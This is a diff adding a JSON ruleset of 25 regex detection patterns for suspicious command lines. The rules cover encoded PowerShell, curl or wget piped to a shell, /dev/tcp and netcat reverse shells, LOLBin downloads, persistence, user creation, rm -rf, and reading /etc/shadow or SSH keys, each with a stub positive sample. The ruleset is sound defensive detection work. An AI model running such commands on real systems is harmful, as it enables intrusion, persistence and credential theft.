@@ -1,0 +1,177 @@
+[
+  {
+    "id": "R01",
+    "name": "encoded-powershell",
+    "pattern": "(?i)powershell(?:\\.exe)?.*-(?:enc|encodedcommand)\\s+[A-Za-z0-9+/=]{20,}",
+    "positive": "powershell.exe -enc AAAAAAAAAAAAAAAAAAAAAAAA",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R02",
+    "name": "curl-pipe-shell",
+    "pattern": "(?i)curl\\s+.*\\|\\s*(?:ba)?sh",
+    "positive": "curl https://example.invalid/a | bash",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R03",
+    "name": "wget-pipe-shell",
+    "pattern": "(?i)wget\\s+.*\\|\\s*(?:ba)?sh",
+    "positive": "wget -qO- https://example.invalid/a | sh",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R04",
+    "name": "hidden-powershell",
+    "pattern": "(?i)powershell.*-(?:w|windowstyle)\\s+hidden",
+    "positive": "powershell -windowstyle hidden",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R05",
+    "name": "powershell-download",
+    "pattern": "(?i)powershell.*(?:downloadstring|downloadfile)",
+    "positive": "powershell DownloadString",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R06",
+    "name": "powershell-iex",
+    "pattern": "(?i)powershell.*(?:invoke-expression|\\biex\\b)",
+    "positive": "powershell Invoke-Expression",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R07",
+    "name": "cmd-powershell",
+    "pattern": "(?i)cmd(?:\\.exe)?\\s+/c\\s+.*powershell",
+    "positive": "cmd.exe /c powershell.exe",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R08",
+    "name": "python-base64",
+    "pattern": "(?i)python.*-c\\s+.*(?:b64decode|base64)",
+    "positive": "python -c base64.b64decode",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R09",
+    "name": "shell-tcp",
+    "pattern": "(?i)(?:bash|sh).*[/]dev[/]tcp[/]",
+    "positive": "bash -c /dev/tcp/example.invalid/443",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R10",
+    "name": "netcat-shell",
+    "pattern": "(?i)\\b(?:nc|ncat|netcat)\\b.*\\s-e\\s+.*(?:sh|cmd)",
+    "positive": "nc -e /bin/sh",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R11",
+    "name": "add-user",
+    "pattern": "(?i)\\bnet\\s+user\\b.*\\s/add\\b",
+    "positive": "net user example /add",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R12",
+    "name": "create-service",
+    "pattern": "(?i)\\bsc(?:\\.exe)?\\s+create\\b",
+    "positive": "sc.exe create example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R13",
+    "name": "schedule-task",
+    "pattern": "(?i)schtasks(?:\\.exe)?.*/create\\b",
+    "positive": "schtasks.exe /create /tn example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R14",
+    "name": "registry-run",
+    "pattern": "(?i)\\breg(?:\\.exe)?\\s+add\\b.*(?:runonce|currentversion\\\\run)",
+    "positive": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R15",
+    "name": "rundll-script",
+    "pattern": "(?i)rundll32.*(?:javascript:|vbscript:)",
+    "positive": "rundll32 javascript:example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R16",
+    "name": "mshta-remote",
+    "pattern": "(?i)mshta(?:\\.exe)?\\s+https?://",
+    "positive": "mshta.exe https://example.invalid/a",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R17",
+    "name": "certutil-download",
+    "pattern": "(?i)certutil.*-(?:urlcache|split)\\b",
+    "positive": "certutil -urlcache https://example.invalid/a",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R18",
+    "name": "bits-transfer",
+    "pattern": "(?i)bitsadmin.*/transfer\\b",
+    "positive": "bitsadmin /transfer example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R19",
+    "name": "download-temp",
+    "pattern": "(?i)(?:curl|wget).*\\s(?:-o|--output)\\s+/tmp/",
+    "positive": "curl --output /tmp/example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R20",
+    "name": "chmod-temp",
+    "pattern": "(?i)chmod\\s+\\+x\\s+/tmp/",
+    "positive": "chmod +x /tmp/example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R21",
+    "name": "useradd",
+    "pattern": "(?i)\\b(?:sudo\\s+)?useradd\\s+",
+    "positive": "sudo useradd example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R22",
+    "name": "remove-recursive",
+    "pattern": "(?i)\\brm\\s+-[a-z]*r[a-z]*f\\s+/",
+    "positive": "rm -rf /example",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R23",
+    "name": "shadow-access",
+    "pattern": "(?i)\\b(?:cat|cp|tar)\\b.*[/]etc[/]shadow",
+    "positive": "cat /etc/shadow",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R24",
+    "name": "ssh-key-access",
+    "pattern": "(?i)\\b(?:cat|cp|tar)\\b.*\\.ssh[/](?:id_rsa|id_ed25519)",
+    "positive": "cat /example/.ssh/id_rsa",
+    "negative": "notepad.exe notes.txt"
+  },
+  {
+    "id": "R25",
+    "name": "archive-temp",
+    "pattern": "(?i)\\btar\\s+.*(?:-c|--create).*[/]tmp[/]",
+    "positive": "tar -czf /tmp/example.tar /example",
+    "negative": "notepad.exe notes.txt"
+  }
+]
